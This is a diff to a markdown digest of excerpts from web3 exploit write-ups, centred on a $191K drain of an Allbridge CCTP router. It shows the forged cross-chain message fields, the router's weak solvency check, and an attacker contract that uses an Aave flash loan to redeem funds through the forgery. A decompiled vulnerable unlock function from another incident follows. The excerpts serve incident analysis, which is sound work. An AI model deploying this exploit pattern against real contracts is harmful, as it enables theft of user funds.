@@ -27,3 +27,92 @@ let refund_amount = balance_left.min(requested_refund);
 ```
 let refund_amount = requested_refund.min(*deposited).min(balance_left);
 ```
+
+## 4. 🌉 Allbridge CCTP Router Drained for $191K via Forged Circle Message
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+version           0x00000001
+sourceDomain      7            (Polygon)
+destinationDomain 6            (Base)
+sender            0x2419…360e  (attacker EOA on Polygon)
+recipient         0xb6fb…16c0  (attacker contract on Base, NOT Circle's TokenMessenger)
+destinationCaller 0xf9b7…b577  (Allbridge's messenger, so only it can redeem)
+--- body ---
+burnToken         0x0
+mintRecipient     0x0
+amount            0xe8d4a51000 (1,000,000 USDC)
+messageSender     0xdac2…ae5c  (copied from remoteTokenMessengers[5])
+maxFee            0
+feeExecuted       0
+hookData          0xe15a0288…c52e
+```
+
+## 5. 🌉 Allbridge CCTP Router Drained for $191K via Forged Circle Message
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+bytes32 messageHash =
+    _calculateMessageHash(_nonce, recipient, destinationToken, normalizedAmount, sourceChain, CHAIN_ID);
+require(!usedMessages[messageHash], "Message already used");
+uint256 receivedAmount = ITokenMessenger(tokenMessengersAddr).receivedTokenAmount(messageHash);
+require(receivedAmount > 0, "Message not received");        // the only solvency test
+usedMessages[messageHash] = true;
+uint256 actualAmount   = _denormalize(normalizedAmount, _getDecimals(intermediaryToken));
+uint256 fee            = (actualAmount * feeBp) / BP_DENOMINATOR;
+uint256 amountAfterFee = actualAmount - fee;
+withdrawableAmount[intermediaryToken] += (receivedAmount - amountAfterFee);
+IERC20(intermediaryToken).safeTransfer(recipientAddr, amountAfterFee);
+```
+
+## 6. 🌉 Allbridge CCTP Router Drained for $191K via Forged Circle Message
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+// run(1_000_000): declared value is 1e12 in USDC units
+function run(uint256 target) external {
+    uint256 amount     = target * 1e6;                      // 1e12 = 1,000,000 USDC
+    uint256 routerBal  = USDC.balanceOf(ROUTER);
+    if (routerBal < amount) {
+        // borrow only the shortfall
+        AAVE_POOL.flashLoanSimple(address(this), USDC, amount - routerBal, abi.encode(amount), 0);
+    } else {
+        _redeem(amount);
+    }
+}
+function executeOperation(address asset, uint256 amount, uint256 premium, address, bytes calldata params)
+    external returns (bool)
+{
+    require(msg.sender == address(AAVE_POOL));
+    IERC20(asset).transfer(ROUTER, amount);                 // top the router up to 1,000,000
+    _redeem(abi.decode(params, (uint256)));                 // take 999,000 back out
+    IERC20(asset).approve(address(AAVE_POOL), amount + premium);
+    return true;
+}
+function _redeem(uint256 amount) internal {
+    Router(ROUTER).receiveToken(
+        amount * 1000,                                      // 1e15 normalized
+        12345, 12345, bytes32(USDC), bytes32(address(this)),
+        address(0), MESSENGER, 0
+    );
+}
+```
+
+## 7. 📉 $16M Lost Across 5 Web3 Exploits
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+function unlockToken(uint256 tokenId) public nonPayable {
+    require(_increaseLockTime[msg.sender][tokenId].field0_0_0);  // locker exists
+    require(_increaseLockTime[msg.sender][tokenId].field0_1_1);  // tokens are locked
+    require(_increaseLockTime[msg.sender][tokenId].field2);       // amount > 0
+    if (block.timestamp > _increaseLockTime[msg.sender][tokenId].field3) {
+        _increaseLockTime[msg.sender][tokenId].field0_1_1 = 0;
+    }
+    v0, v1 = _increaseLockTime[msg.sender][tokenId].field5_0_19.balanceOf(this);
+    require(v1 >= _increaseLockTime[msg.sender][tokenId].field2);
+    v2, v3 = _increaseLockTime[msg.sender][tokenId].field5_0_19.transfer(
+        msg.sender, _increaseLockTime[msg.sender][tokenId].field2
+    );
+}
+```
